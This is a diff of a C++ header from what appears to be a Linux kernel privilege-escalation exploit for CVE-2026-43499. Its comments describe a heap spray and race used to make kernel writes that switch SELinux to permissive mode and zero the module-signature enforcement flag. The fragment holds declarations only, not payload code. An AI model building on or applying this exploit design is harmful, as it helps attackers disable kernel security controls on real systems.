@@ -9,18 +9,17 @@
 
 namespace lsprivilege::session::backend {
     struct Cve2026_43499Policy final {
-        /* setup + one-shot stage selected by RuntimeConfig::run_mode:
-         *   W1Only   -> one multicast W1 write (SELinux Permissive) then exit
-         *   ZeroOnly -> one multicast zero write to sig_enforce then exit */
-        [[nodiscard]] static StageResult run_recover(
+        /* setup + one multicast kernel write selected by RuntimeConfig::write:
+         *   leaf=true  -> pure 8-byte zero write
+         *   leaf=false -> page-derived preserve-child write (selinux layout) */
+        [[nodiscard]] static StageResult run_write(
                 ExploitSession &session,
                 const profile::kernel_offsets &decoded);
 
         /* One multicast route write: heap spray + PI race. */
         [[nodiscard]] static Status attack_write(
                 ExploitSession &session,
-                const memory::WriteRequest &request,
-                const char *desc);
+                const memory::WriteRequest &request);
 
         [[nodiscard]] static StageResult run_setup(
                 ExploitSession &session,
